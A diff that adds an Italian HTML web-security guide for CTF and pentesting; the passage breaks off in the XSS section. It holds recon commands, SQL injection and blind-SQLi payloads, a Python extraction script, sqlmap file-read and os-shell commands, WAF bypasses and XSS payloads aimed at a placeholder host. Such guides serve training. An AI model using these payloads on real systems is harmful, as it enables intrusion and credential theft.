@@ -1,0 +1,1585 @@
+<!DOCTYPE html>
+<html lang="it">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>🌐 Web Security — Guida Completa CTF & Pentesting</title>
+    <style>
+        :root {
+            --bg-primary: #060a12;
+            --bg-secondary: #0c1220;
+            --bg-card: #121d30;
+            --bg-code: #0a0f1a;
+            --accent-green: #00ff9d;
+            --accent-blue: #3b82f6;
+            --accent-purple: #a855f7;
+            --accent-red: #ef4444;
+            --accent-yellow: #eab308;
+            --accent-orange: #f97316;
+            --accent-cyan: #06b6d4;
+            --accent-pink: #ec4899;
+            --text-primary: #e2e8f0;
+            --text-secondary: #94a3b8;
+            --border-color: #1e3a5f;
+        }
+        *{margin:0;padding:0;box-sizing:border-box}
+        body{font-family:'Segoe UI','Inter',-apple-system,sans-serif;background:var(--bg-primary);color:var(--text-primary);line-height:1.75;overflow-x:hidden}
+        ::-webkit-scrollbar{width:8px}
+        ::-webkit-scrollbar-track{background:var(--bg-primary)}
+        ::-webkit-scrollbar-thumb{background:var(--accent-green);border-radius:4px}
+        .bg-grid{position:fixed;inset:0;background-image:linear-gradient(rgba(0,255,157,.012) 1px,transparent 1px),linear-gradient(90deg,rgba(0,255,157,.012) 1px,transparent 1px);background-size:60px 60px;pointer-events:none;z-index:-1}
+
+        .hero{position:relative;text-align:center;padding:80px 20px 60px;background:linear-gradient(135deg,#060a12 0%,#0f1838 50%,#060a12 100%);border-bottom:1px solid var(--border-color);overflow:hidden}
+        .hero::before{content:'';position:absolute;inset:0;background:radial-gradient(circle at 30% 50%,rgba(59,130,246,.07) 0%,transparent 50%),radial-gradient(circle at 70% 50%,rgba(239,68,68,.06) 0%,transparent 50%)}
+        .hero h1{font-size:2.8em;position:relative;background:linear-gradient(135deg,var(--accent-blue),var(--accent-cyan),var(--accent-green));-webkit-background-clip:text;-webkit-text-fill-color:transparent;background-clip:text;margin-bottom:12px}
+        .hero .subtitle{font-size:1.15em;color:var(--text-secondary);position:relative}
+
+        .toc{max-width:1200px;margin:40px auto;padding:0 20px}
+        .toc-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(240px,1fr));gap:11px}
+        .toc-item{display:flex;align-items:center;gap:10px;padding:12px 16px;background:var(--bg-card);border:1px solid var(--border-color);border-radius:10px;text-decoration:none;color:var(--text-primary);transition:all .3s;font-size:.92em}
+        .toc-item:hover{border-color:var(--accent-blue);transform:translateY(-2px);box-shadow:0 5px 20px rgba(59,130,246,.12)}
+        .toc-item .num{background:linear-gradient(135deg,var(--accent-blue),var(--accent-cyan));color:var(--bg-primary);font-weight:800;width:28px;height:28px;border-radius:7px;display:flex;align-items:center;justify-content:center;font-size:.78em;flex-shrink:0}
+
+        .container{max-width:1200px;margin:0 auto;padding:20px}
+        .section{margin-bottom:60px;scroll-margin-top:30px}
+        .section-title{font-size:1.85em;margin-bottom:22px;padding-bottom:10px;border-bottom:2px solid var(--border-color);display:flex;align-items:center;gap:10px}
+        h3{font-size:1.3em;color:var(--accent-cyan);margin:26px 0 14px;display:flex;align-items:center;gap:8px}
+        h4{font-size:1.08em;color:var(--accent-purple);margin:18px 0 10px}
+        h5{font-size:.98em;color:var(--accent-orange);margin:14px 0 8px}
+        p{color:var(--text-secondary);margin-bottom:13px}
+
+        .card{background:var(--bg-card);border:1px solid var(--border-color);border-radius:12px;padding:22px;margin-bottom:18px}
+        .card.warning{border-left:4px solid var(--accent-yellow)}
+        .card.danger{border-left:4px solid var(--accent-red)}
+        .card.tip{border-left:4px solid var(--accent-green)}
+        .card.info{border-left:4px solid var(--accent-blue)}
+        .card-header{font-weight:700;font-size:1.05em;margin-bottom:8px;display:flex;align-items:center;gap:8px}
+
+        .code-block{position:relative;background:var(--bg-code);border:1px solid var(--border-color);border-radius:10px;margin:14px 0;overflow:hidden}
+        .code-header{display:flex;align-items:center;justify-content:space-between;padding:8px 16px;background:rgba(255,255,255,.025);border-bottom:1px solid var(--border-color);font-size:.82em}
+        .code-header .lang{color:var(--accent-green);font-weight:600}
+        .code-header .badge{padding:2px 10px;border-radius:20px;font-size:.78em;font-weight:600}
+        .badge-http{background:rgba(59,130,246,.12);color:var(--accent-blue)}
+        .badge-js{background:rgba(234,179,8,.12);color:var(--accent-yellow)}
+        .badge-sql{background:rgba(239,68,68,.12);color:var(--accent-red)}
+        .badge-php{background:rgba(168,85,247,.12);color:var(--accent-purple)}
+        .badge-py{background:rgba(55,118,171,.12);color:#3776ab}
+        .badge-bash{background:rgba(0,255,157,.12);color:var(--accent-green)}
+        .badge-html{background:rgba(249,115,22,.12);color:var(--accent-orange)}
+        .badge-burp{background:rgba(236,72,153,.12);color:var(--accent-pink)}
+        .badge-curl{background:rgba(6,182,212,.12);color:var(--accent-cyan)}
+
+        pre{padding:16px;overflow-x:auto;font-family:'Cascadia Code','Fira Code','JetBrains Mono',monospace;font-size:.87em;line-height:1.65}
+        code{font-family:'Cascadia Code','Fira Code','JetBrains Mono',monospace}
+        .il{background:rgba(0,255,157,.1);color:var(--accent-green);padding:2px 7px;border-radius:4px;font-size:.87em}
+
+        .cm{color:#6a737d}.kw{color:#ff7b72}.fn{color:#d2a8ff}.str{color:#a5d6ff}.num{color:#79c0ff}.var{color:#ffa657}.op{color:#ff7b72}.tag{color:#7ee787}.attr{color:#79c0ff}.val{color:#a5d6ff}.prompt{color:#00ff9d}.out{color:#8b949e}.vuln{color:#ef4444;font-weight:600}.safe{color:#00ff9d}
+
+        table{width:100%;border-collapse:collapse;margin:14px 0;font-size:.89em}
+        th{background:rgba(59,130,246,.07);color:var(--accent-blue);padding:11px 14px;text-align:left;border-bottom:2px solid var(--border-color)}
+        td{padding:9px 14px;border-bottom:1px solid rgba(255,255,255,.04);color:var(--text-secondary)}
+        tr:hover td{background:rgba(255,255,255,.02)}
+
+        ul,ol{margin:10px 0 14px 20px;color:var(--text-secondary)}
+        li{margin-bottom:5px}
+        li strong{color:var(--text-primary)}
+
+        .dual-panel{display:grid;grid-template-columns:1fr 1fr;gap:14px;margin:14px 0}
+        @media(max-width:850px){.dual-panel{grid-template-columns:1fr}.hero h1{font-size:2em}.toc-grid{grid-template-columns:repeat(auto-fit,minmax(200px,1fr))}}
+
+        .example-scenario{background:linear-gradient(135deg,rgba(59,130,246,.04),rgba(0,255,157,.03));border:1px solid var(--border-color);border-radius:12px;padding:22px;margin:18px 0}
+        .example-scenario h4{color:var(--accent-orange);margin-top:0}
+
+        .edge-badge{display:inline-block;background:rgba(239,68,68,.14);color:var(--accent-red);font-size:.73em;padding:2px 8px;border-radius:4px;font-weight:700;margin-left:6px;vertical-align:middle}
+        .diff-easy{display:inline-block;padding:2px 9px;border-radius:4px;font-size:.78em;font-weight:700;background:rgba(0,255,157,.14);color:var(--accent-green)}
+        .diff-medium{display:inline-block;padding:2px 9px;border-radius:4px;font-size:.78em;font-weight:700;background:rgba(234,179,8,.14);color:var(--accent-yellow)}
+        .diff-hard{display:inline-block;padding:2px 9px;border-radius:4px;font-size:.78em;font-weight:700;background:rgba(239,68,68,.14);color:var(--accent-red)}
+
+        .cheatsheet-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(260px,1fr));gap:10px;margin:14px 0}
+        .cheat-item{background:var(--bg-code);border:1px solid var(--border-color);border-radius:8px;padding:11px 14px}
+        .cheat-item .cheat-cmd{font-family:'Cascadia Code',monospace;color:var(--accent-green);font-size:.87em}
+        .cheat-item .cheat-desc{color:var(--text-secondary);font-size:.79em;margin-top:3px}
+
+        .highlight-box{background:rgba(59,130,246,.04);border:1px dashed var(--accent-blue);border-radius:8px;padding:14px 18px;margin:14px 0}
+        hr{border:none;border-top:1px solid var(--border-color);margin:30px 0}
+        footer{text-align:center;padding:40px 20px;border-top:1px solid var(--border-color);color:var(--text-secondary);font-size:.87em}
+
+        .tool-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(270px,1fr));gap:14px;margin:18px 0}
+        .tool-card{background:var(--bg-card);border:1px solid var(--border-color);border-radius:10px;padding:17px;transition:all .3s}
+        .tool-card:hover{border-color:var(--accent-blue)}
+        .tool-name{font-size:1.08em;font-weight:700;color:var(--accent-green);margin-bottom:4px}
+        .tool-desc{font-size:.86em;color:var(--text-secondary)}
+
+        .step-list{counter-reset:steps;list-style:none;margin-left:0}
+        .step-list li{counter-increment:steps;padding:9px 14px 9px 48px;position:relative;margin-bottom:8px;background:rgba(255,255,255,.02);border-radius:8px}
+        .step-list li::before{content:counter(steps);position:absolute;left:10px;top:9px;width:24px;height:24px;background:var(--accent-blue);color:#fff;border-radius:50%;display:flex;align-items:center;justify-content:center;font-weight:800;font-size:.78em}
+
+        .severity{display:inline-block;padding:2px 9px;border-radius:4px;font-size:.75em;font-weight:700}
+        .sev-critical{background:rgba(239,68,68,.2);color:#ff6b6b}
+        .sev-high{background:rgba(249,115,22,.2);color:var(--accent-orange)}
+        .sev-medium{background:rgba(234,179,8,.2);color:var(--accent-yellow)}
+        .sev-low{background:rgba(0,255,157,.15);color:var(--accent-green)}
+
+        .vuln-header{display:flex;align-items:center;gap:12px;margin-bottom:10px;flex-wrap:wrap}
+        .vuln-header h3{margin:0}
+
+        .flow{display:flex;flex-wrap:wrap;align-items:center;gap:10px;margin:18px 0;justify-content:center}
+        .flow-step{background:var(--bg-card);border:1px solid var(--border-color);padding:11px 18px;border-radius:10px;font-weight:600;font-size:.88em;text-align:center}
+        .flow-arrow{color:var(--accent-blue);font-size:1.3em}
+    </style>
+</head>
+<body>
+<div class="bg-grid"></div>
+
+<header class="hero">
+    <h1>🌐 Web Security</h1>
+    <p class="subtitle">Guida completa per CTF & Pentesting — Vulnerabilità, payload, bypass, edge cases, tool</p>
+</header>
+
+<nav class="toc">
+    <div class="toc-grid">
+        <a href="#s1"  class="toc-item"><span class="num">01</span> Metodologia & Recon</a>
+        <a href="#s2"  class="toc-item"><span class="num">02</span> Tool Essenziali</a>
+        <a href="#s3"  class="toc-item"><span class="num">03</span> SQL Injection</a>
+        <a href="#s4"  class="toc-item"><span class="num">04</span> Cross-Site Scripting (XSS)</a>
+        <a href="#s5"  class="toc-item"><span class="num">05</span> Command Injection</a>
+        <a href="#s6"  class="toc-item"><span class="num">06</span> Path Traversal & LFI/RFI</a>
+        <a href="#s7"  class="toc-item"><span class="num">07</span> Server-Side Template Injection</a>
+        <a href="#s8"  class="toc-item"><span class="num">08</span> Insecure Deserialization</a>
+        <a href="#s9"  class="toc-item"><span class="num">09</span> Auth Bypass & Session</a>
+        <a href="#s10" class="toc-item"><span class="num">10</span> SSRF & XXE</a>
+        <a href="#s11" class="toc-item"><span class="num">11</span> File Upload</a>
+        <a href="#s12" class="toc-item"><span class="num">12</span> CSRF & CORS & IDOR</a>
+        <a href="#s13" class="toc-item"><span class="num">13</span> JWT Attacks</a>
+        <a href="#s14" class="toc-item"><span class="num">14</span> Prototype Pollution & NoSQL</a>
+        <a href="#s15" class="toc-item"><span class="num">15</span> Race Conditions & Logic Bugs</a>
+        <a href="#s16" class="toc-item"><span class="num">16</span> Edge Cases & WAF Bypass</a>
+        <a href="#s17" class="toc-item"><span class="num">17</span> Esempi CTF Completi</a>
+        <a href="#s18" class="toc-item"><span class="num">18</span> Cheatsheet Mega-Rapido</a>
+    </div>
+</nav>
+
+<main class="container">
+
+<!-- ==================== SEZIONE 1 ==================== -->
+<section id="s1" class="section">
+    <h2 class="section-title">🗺️ 1. Metodologia & Recon</h2>
+
+    <div class="flow">
+        <div class="flow-step">🔍 Recon &<br>Enumeration</div>
+        <span class="flow-arrow">→</span>
+        <div class="flow-step">📡 Mapping<br>Endpoints</div>
+        <span class="flow-arrow">→</span>
+        <div class="flow-step">🧪 Test<br>Input Points</div>
+        <span class="flow-arrow">→</span>
+        <div class="flow-step">💉 Exploit<br>Vulnerability</div>
+        <span class="flow-arrow">→</span>
+        <div class="flow-step">🔑 Capture<br>Flag</div>
+    </div>
+
+    <h3>🔍 Step 1: Ricognizione</h3>
+    <div class="code-block">
+        <div class="code-header"><span class="lang">Bash</span><span class="badge badge-bash">Recon</span></div>
+        <pre><span class="cm"># ===== ENUMERATION RAPIDA =====</span>
+
+<span class="cm"># Controlla headers HTTP</span>
+<span class="prompt">$</span> curl -I http://target.ctf
+<span class="out">HTTP/1.1 200 OK
+Server: Apache/2.4.49              ← versione! Cerca CVE
+X-Powered-By: PHP/7.4.3           ← tecnologia backend
+Set-Cookie: PHPSESSID=abc123      ← sessioni PHP</span>
+
+<span class="cm"># Controlla robots.txt e sitemap</span>
+<span class="prompt">$</span> curl http://target.ctf/robots.txt
+<span class="out">Disallow: /admin/
+Disallow: /backup/
+Disallow: /flag.txt                ← LOL</span>
+
+<span class="prompt">$</span> curl http://target.ctf/sitemap.xml
+
+<span class="cm"># Directory brute-force</span>
+<span class="prompt">$</span> gobuster dir -u http://target.ctf -w /usr/share/wordlists/dirb/common.txt -x php,txt,bak,html
+<span class="prompt">$</span> feroxbuster -u http://target.ctf -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt
+<span class="prompt">$</span> dirsearch -u http://target.ctf -e php,html,js,txt,bak
+
+<span class="cm"># Subdomain enumeration</span>
+<span class="prompt">$</span> ffuf -u http://FUZZ.target.ctf -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt
+<span class="prompt">$</span> gobuster dns -d target.ctf -w subdomains.txt
+
+<span class="cm"># Tecnologia detection</span>
+<span class="prompt">$</span> whatweb http://target.ctf
+<span class="prompt">$</span> wappalyzer   <span class="cm"># browser extension</span>
+
+<span class="cm"># Cerca file di backup / source code esposto</span>
+<span class="prompt">$</span> curl http://target.ctf/.git/HEAD           <span class="cm"># Git repo esposto!</span>
+<span class="prompt">$</span> curl http://target.ctf/.env                <span class="cm"># Credenziali!</span>
+<span class="prompt">$</span> curl http://target.ctf/wp-config.php.bak   <span class="cm"># Backup config</span>
+<span class="prompt">$</span> curl http://target.ctf/.DS_Store           <span class="cm"># macOS directory listing</span>
+<span class="prompt">$</span> curl http://target.ctf/web.config           <span class="cm"># IIS config</span>
+<span class="prompt">$</span> curl http://target.ctf/server-status        <span class="cm"># Apache status page</span>
+
+<span class="cm"># Git repo dump</span>
+<span class="prompt">$</span> git-dumper http://target.ctf/.git/ ./dumped_repo
+<span class="prompt">$</span> cd dumped_repo && git log --oneline
+<span class="prompt">$</span> git diff HEAD~5          <span class="cm"># cerca credenziali in commit vecchi</span>
+
+<span class="cm"># Source code nei commenti HTML</span>
+<span class="prompt">$</span> curl -s http://target.ctf | grep -i "<!--"
+<span class="prompt">$</span> curl -s http://target.ctf | grep -iE "flag|password|secret|TODO|FIXME"
+
+<span class="cm"># JavaScript file → endpoint nascosti, API keys</span>
+<span class="prompt">$</span> curl -s http://target.ctf | grep -oE 'src="[^"]*\.js"'
+<span class="prompt">$</span> curl -s http://target.ctf/static/app.js | grep -iE "api|endpoint|secret|key|token|flag"</pre>
+    </div>
+
+    <div class="card tip">
+        <div class="card-header">💡 Checklist CTF Web — Prima cosa da fare</div>
+        <ul>
+            <li>✅ <strong>View source</strong> (Ctrl+U) — commenti HTML, JS inline</li>
+            <li>✅ <strong>DevTools → Network</strong> — headers, cookies, richieste nascoste</li>
+            <li>✅ <strong>DevTools → Storage</strong> — cookie values, localStorage, sessionStorage</li>
+            <li>✅ <span class="il">/robots.txt</span>, <span class="il">/.git/</span>, <span class="il">/.env</span>, <span class="il">/backup/</span></li>
+            <li>✅ <strong>Burp Suite proxy</strong> — intercetta e modifica ogni richiesta</li>
+            <li>✅ <strong>Prova input speciali</strong>: <span class="il">' " &lt; > {{ }} $() ; | `</span></li>
+        </ul>
+    </div>
+</section>
+
+<!-- ==================== SEZIONE 2 ==================== -->
+<section id="s2" class="section">
+    <h2 class="section-title">🧰 2. Tool Essenziali</h2>
+    <div class="tool-grid">
+        <div class="tool-card"><div class="tool-name">Burp Suite</div><div class="tool-desc">Proxy HTTP intercettante. Repeater, Intruder, Scanner. Lo strumento #1 per web testing.</div></div>
+        <div class="tool-card"><div class="tool-name">curl</div><div class="tool-desc">Client HTTP da CLI. Controlla headers, cookies, POST data, follow redirect.</div></div>
+        <div class="tool-card"><div class="tool-name">ffuf</div><div class="tool-desc">Fuzzer HTTP velocissimo. Directory brute-force, parametri, subdomain, valori.</div></div>
+        <div class="tool-card"><div class="tool-name">SQLMap</div><div class="tool-desc">Automazione SQL injection. Detecta e exploita SQLi in modo automatico.</div></div>
+        <div class="tool-card"><div class="tool-name">Gobuster / Dirsearch</div><div class="tool-desc">Directory & file enumeration. Wordlist-based brute-force su path web.</div></div>
+        <div class="tool-card"><div class="tool-name">Nikto</div><div class="tool-desc">Scanner di vulnerabilità web. Trova file pericolosi, config errate, versioni vecchie.</div></div>
+        <div class="tool-card"><div class="tool-name">Postman / Insomnia</div><div class="tool-desc">Client API con GUI. Utile per testare REST/GraphQL API con facilità.</div></div>
+        <div class="tool-card"><div class="tool-name">jwt_tool</div><div class="tool-desc">Analisi e attacco JWT. Testa alg:none, brute-force secret, key confusion.</div></div>
+        <div class="tool-card"><div class="tool-name">wfuzz</div><div class="tool-desc">Fuzzer web versatile. Supporta bruteforce di parametri, headers, cookie.</div></div>
+        <div class="tool-card"><div class="tool-name">git-dumper</div><div class="tool-desc">Dumpa repository Git esposti (.git/). Ricostruisce il source code completo.</div></div>
+        <div class="tool-card"><div class="tool-name">CyberChef</div><div class="tool-desc">Tool online per encoding/decoding. Base64, URL encode, XOR, hex. Essenziale.</div></div>
+        <div class="tool-card"><div class="tool-name">SecLists</div><div class="tool-desc">Raccolta di wordlist per fuzzing. Usernames, password, directory, payloads.</div></div>
+    </div>
+</section>
+
+<!-- ==================== SEZIONE 3 ==================== -->
+<section id="s3" class="section">
+    <h2 class="section-title">💉 3. SQL Injection (SQLi)</h2>
+
+    <div class="vuln-header">
+        <span class="severity sev-critical">CRITICAL</span>
+        <p style="margin:0">Inserimento di codice SQL malevolo in input utente non sanitizzato.</p>
+    </div>
+
+    <h3>🔍 Detection — Trovare SQLi</h3>
+    <div class="code-block">
+        <div class="code-header"><span class="lang">Test payloads</span><span class="badge badge-sql">SQL</span></div>
+        <pre><span class="cm">-- ===== DETECTION: inserisci in ogni campo input =====</span>
+
+<span class="cm">-- Errore di sintassi? → probabile SQLi</span>
+<span class="vuln">'</span>
+<span class="vuln">"</span>
+<span class="vuln">\</span>
+<span class="vuln">)</span>
+<span class="vuln">')</span>
+
+<span class="cm">-- Tautologia: se la pagina cambia, c'è SQLi</span>
+<span class="vuln">' OR 1=1-- -</span>
+<span class="vuln">' OR '1'='1</span>
+<span class="vuln">" OR 1=1-- -</span>
+<span class="vuln">1 OR 1=1</span>
+<span class="vuln">admin' --</span>
+
+<span class="cm">-- Confronto vero vs falso (Blind)</span>
+<span class="vuln">' AND 1=1-- -</span>     <span class="cm">← pagina normale</span>
+<span class="vuln">' AND 1=2-- -</span>     <span class="cm">← pagina diversa → Blind SQLi confermata!</span>
+
+<span class="cm">-- Time-based Blind</span>
+<span class="vuln">' AND SLEEP(5)-- -</span>         <span class="cm">← MySQL: risposta dopo 5 sec?</span>
+<span class="vuln">'; WAITFOR DELAY '0:0:5'--</span> <span class="cm">← MSSQL</span>
+<span class="vuln">' AND pg_sleep(5)-- -</span>      <span class="cm">← PostgreSQL</span>
+
+<span class="cm">-- Stacking queries</span>
+<span class="vuln">'; SELECT 1-- -</span></pre>
+    </div>
+
+    <h3>🎯 Exploitation — Union-Based SQLi</h3>
+    <div class="code-block">
+        <div class="code-header"><span class="lang">SQL Injection — Union Based</span><span class="badge badge-sql">SQL</span></div>
+        <pre><span class="cm">-- ===== STEP 1: Trova il numero di colonne =====</span>
+<span class="vuln">' ORDER BY 1-- -</span>     <span class="cm">← OK</span>
+<span class="vuln">' ORDER BY 2-- -</span>     <span class="cm">← OK</span>
+<span class="vuln">' ORDER BY 3-- -</span>     <span class="cm">← OK</span>
+<span class="vuln">' ORDER BY 4-- -</span>     <span class="cm">← ERRORE! → 3 colonne</span>
+
+<span class="cm">-- Alternativa:</span>
+<span class="vuln">' UNION SELECT NULL-- -</span>         <span class="cm">← errore</span>
+<span class="vuln">' UNION SELECT NULL,NULL-- -</span>    <span class="cm">← errore</span>
+<span class="vuln">' UNION SELECT NULL,NULL,NULL-- -</span> <span class="cm">← OK! 3 colonne</span>
+
+<span class="cm">-- ===== STEP 2: Trova quale colonna viene visualizzata =====</span>
+<span class="vuln">' UNION SELECT 'AAA','BBB','CCC'-- -</span>
+<span class="cm">-- Guarda quale stringa appare nella pagina (es. BBB → colonna 2)</span>
+
+<span class="cm">-- ===== STEP 3: Estrai informazioni =====</span>
+
+<span class="cm">-- Versione database</span>
+<span class="vuln">' UNION SELECT NULL,version(),NULL-- -</span>         <span class="cm">-- MySQL/PostgreSQL</span>
+<span class="vuln">' UNION SELECT NULL,@@version,NULL-- -</span>         <span class="cm">-- MySQL/MSSQL</span>
+<span class="vuln">' UNION SELECT NULL,sqlite_version(),NULL-- -</span>  <span class="cm">-- SQLite</span>
+
+<span class="cm">-- Database corrente</span>
+<span class="vuln">' UNION SELECT NULL,database(),NULL-- -</span>         <span class="cm">-- MySQL</span>
+<span class="vuln">' UNION SELECT NULL,current_database(),NULL-- -</span> <span class="cm">-- PostgreSQL</span>
+
+<span class="cm">-- ===== STEP 4: Enumera tabelle =====</span>
+
+<span class="cm">-- MySQL</span>
+<span class="vuln">' UNION SELECT NULL,GROUP_CONCAT(table_name),NULL FROM information_schema.tables WHERE table_schema=database()-- -</span>
+<span class="out">→ users,posts,flags</span>
+
+<span class="cm">-- SQLite</span>
+<span class="vuln">' UNION SELECT NULL,GROUP_CONCAT(name),NULL FROM sqlite_master WHERE type='table'-- -</span>
+
+<span class="cm">-- PostgreSQL</span>
+<span class="vuln">' UNION SELECT NULL,string_agg(table_name,','),NULL FROM information_schema.tables WHERE table_schema='public'-- -</span>
+
+<span class="cm">-- ===== STEP 5: Enumera colonne =====</span>
+<span class="vuln">' UNION SELECT NULL,GROUP_CONCAT(column_name),NULL FROM information_schema.columns WHERE table_name='flags'-- -</span>
+<span class="out">→ id,flag_value,created_at</span>
+
+<span class="cm">-- ===== STEP 6: Estrai dati =====</span>
+<span class="vuln">' UNION SELECT NULL,GROUP_CONCAT(flag_value),NULL FROM flags-- -</span>
+<span class="out">→ flag{sql_1nj3ct10n_m4st3r}</span>
+
+<span class="cm">-- Estrai username e password</span>
+<span class="vuln">' UNION SELECT NULL,GROUP_CONCAT(username,':',password SEPARATOR '\n'),NULL FROM users-- -</span></pre>
+    </div>
+
+    <h3>👁️ Blind SQLi — Estrazione bit-per-bit</h3>
+    <div class="code-block">
+        <div class="code-header"><span class="lang">Blind SQLi</span><span class="badge badge-sql">SQL</span></div>
+        <pre><span class="cm">-- Boolean-based: la pagina cambia se la condizione è vera</span>
+<span class="cm">-- Estrai il primo carattere della password admin:</span>
+
+<span class="vuln">' AND SUBSTRING((SELECT password FROM users WHERE username='admin'),1,1)='a'-- -</span>
+<span class="cm">-- Testa 'a','b','c',... fino a trovare la risposta diversa</span>
+
+<span class="cm">-- Più efficiente con ASCII:</span>
+<span class="vuln">' AND ASCII(SUBSTRING((SELECT password FROM users LIMIT 1),1,1))>96-- -</span>   <span class="cm">-- binary search!</span>
+<span class="vuln">' AND ASCII(SUBSTRING((SELECT password FROM users LIMIT 1),1,1))>109-- -</span>
+<span class="cm">-- ... e così via con binary search</span>
+
+<span class="cm">-- Time-based: se non c'è differenza visuale</span>
+<span class="vuln">' AND IF(SUBSTRING(database(),1,1)='c',SLEEP(3),0)-- -</span>
+<span class="cm">-- Se la risposta tarda 3 sec → primo char del DB è 'c'</span></pre>
+    </div>
+
+    <div class="code-block">
+        <div class="code-header"><span class="lang">Python — Blind SQLi Automation</span><span class="badge badge-py">Python</span></div>
+        <pre><span class="kw">import</span> requests
+<span class="kw">import</span> string
+
+<span class="var">url</span> = <span class="str">"http://target.ctf/login"</span>
+<span class="var">charset</span> = string.ascii_lowercase + string.digits + <span class="str">"_{}"</span>
+<span class="var">flag</span> = <span class="str">""</span>
+
+<span class="kw">for</span> pos <span class="kw">in</span> <span class="fn">range</span>(<span class="num">1</span>, <span class="num">50</span>):
+    <span class="kw">for</span> c <span class="kw">in</span> <span class="var">charset</span>:
+        <span class="var">payload</span> = <span class="str">f"' AND SUBSTRING((SELECT flag_value FROM flags LIMIT 1),{pos},1)='{c}'-- -"</span>
+        <span class="var">r</span> = requests.<span class="fn">post</span>(<span class="var">url</span>, data={<span class="str">"username"</span>: <span class="var">payload</span>, <span class="str">"password"</span>: <span class="str">"x"</span>})
+
+        <span class="kw">if</span> <span class="str">"Welcome"</span> <span class="kw">in</span> <span class="var">r</span>.text:    <span class="cm"># condizione "true"</span>
+            <span class="var">flag</span> += c
+            <span class="fn">print</span>(<span class="str">f"[+] {flag}"</span>)
+            <span class="kw">break</span>
+    <span class="kw">else</span>:
+        <span class="kw">break</span>
+
+<span class="fn">print</span>(<span class="str">f"Flag: {flag}"</span>)</pre>
+    </div>
+
+    <h3>🤖 SQLMap — Automazione</h3>
+    <div class="code-block">
+        <div class="code-header"><span class="lang">Bash — SQLMap</span><span class="badge badge-bash">SQLMap</span></div>
+        <pre><span class="cm"># Scansione base</span>
+<span class="prompt">$</span> sqlmap -u "http://target.ctf/search?q=test" --batch --dbs
+
+<span class="cm"># POST request</span>
+<span class="prompt">$</span> sqlmap -u "http://target.ctf/login" --data="username=admin&password=test" --batch --dbs
+
+<span class="cm"># Con cookie di sessione</span>
+<span class="prompt">$</span> sqlmap -u "http://target.ctf/profile?id=1" --cookie="session=abc123" --batch --dump
+
+<span class="cm"># Salva richiesta da Burp e usa quella</span>
+<span class="prompt">$</span> sqlmap -r request.txt --batch --dump
+
+<span class="cm"># Specifica il DB backend</span>
+<span class="prompt">$</span> sqlmap -u "http://target.ctf/?id=1" --dbms=sqlite --dump
+
+<span class="cm"># Enumera tutto</span>
+<span class="prompt">$</span> sqlmap -u "http://target.ctf/?id=1" --batch --dbs
+<span class="prompt">$</span> sqlmap -u "http://target.ctf/?id=1" --batch -D ctfdb --tables
+<span class="prompt">$</span> sqlmap -u "http://target.ctf/?id=1" --batch -D ctfdb -T flags --dump
+
+<span class="cm"># File read (MySQL con FILE privilege)</span>
+<span class="prompt">$</span> sqlmap -u "http://target.ctf/?id=1" --file-read="/etc/passwd"
+<span class="prompt">$</span> sqlmap -u "http://target.ctf/?id=1" --file-read="/var/www/html/config.php"
+
+<span class="cm"># OS Shell (se hai permessi)</span>
+<span class="prompt">$</span> sqlmap -u "http://target.ctf/?id=1" --os-shell</pre>
+    </div>
+
+    <div class="card danger">
+        <div class="card-header">🚨 Edge Cases SQLi</div>
+        <ul>
+            <li><strong>WAF blocca spazi</strong> → usa <span class="il">/**/</span> o <span class="il">%09</span> (tab) come separatore: <span class="il">'/**/OR/**/1=1--</span></li>
+            <li><strong>WAF blocca <span class="il">UNION</span></strong> → <span class="il">UnIoN</span>, <span class="il">UNI%4FN</span>, <span class="il">/*!UNION*/</span></li>
+            <li><strong>Filtro su quote</strong> → usa valori numerici o hex: <span class="il">0x666c6167</span> = "flag"</li>
+            <li><strong>Seconda query (second-order SQLi)</strong> → il payload è salvato nel DB e eseguito in un'altra query più tardi</li>
+            <li><strong>SQLite</strong> → no <span class="il">information_schema</span>, usa <span class="il">sqlite_master</span></li>
+            <li><strong>Commento finale</strong> → prova <span class="il">-- -</span> (con spazio), <span class="il">#</span>, <span class="il">%23</span>, <span class="il">;</span></li>
+            <li><strong>Inserisce nel INSERT</strong> → <span class="il">') ; DROP TABLE--</span> o <span class="il">',1,(SELECT ...))--</span></li>
+        </ul>
+    </div>
+</section>
+
+<!-- ==================== SEZIONE 4 ==================== -->
+<section id="s4" class="section">
+    <h2 class="section-title">🪞 4. Cross-Site Scripting (XSS)</h2>
+    <div class="vuln-header"><span class="severity sev-high">HIGH</span></div>
+
+    <h3>Tipi di XSS</h3>
+    <table>
+        <tr><th>Tipo</th><th>Dove</th><th>Persistente?</th><th>Esempio</th></tr>
+        <tr><td><strong>Reflected</strong></td><td>Il payload è nell'URL/parametro e riflesso nella risposta</td><td>No</td><td>Pagina di ricerca</td></tr>
+        <tr><td><strong>Stored</strong></td><td>Il payload è salvato nel DB e mostrato a tutti gli utenti</td><td>Sì</td><td>Commenti, profilo</td></tr>
+        <tr><td><strong>DOM-based</strong></td><td>Il payload è processato dal JavaScript client-side</td><td>No</td><td>document.location.hash</td></tr>
+    </table>
+
+    <h3>🎯 Payload XSS — Dal base al bypass</h3>
+    <div class="code-block">
+        <div class="code-header"><span class="lang">XSS Payloads</span><span class="badge badge-js">JavaScript</span></div>
+        <pre><span class="cm">&lt;!-- ===== BASIC ===== --&gt;</span>
+<span class="vuln">&lt;script&gt;alert(1)&lt;/script&gt;</span>
+<span class="vuln">&lt;script&gt;alert(document.cookie)&lt;/script&gt;</span>
+<span class="vuln">&lt;script&gt;alert(document.domain)&lt;/script&gt;</span>
+
+<span class="cm">&lt;!-- ===== EVENT HANDLERS (no tag script) ===== --&gt;</span>
+<span class="vuln">&lt;img src=x onerror=alert(1)&gt;</span>
+<span class="vuln">&lt;svg onload=alert(1)&gt;</span>
+<span class="vuln">&lt;body onload=alert(1)&gt;</span>
+<span class="vuln">&lt;input onfocus=alert(1) autofocus&gt;</span>
+<span class="vuln">&lt;details open ontoggle=alert(1)&gt;</span>
+<span class="vuln">&lt;marquee onstart=alert(1)&gt;</span>
+<span class="vuln">&lt;video&gt;&lt;source onerror=alert(1)&gt;</span>
+<span class="vuln">&lt;audio src=x onerror=alert(1)&gt;</span>
+
+<span class="cm">&lt;!-- ===== HREF/SRC ===== --&gt;</span>
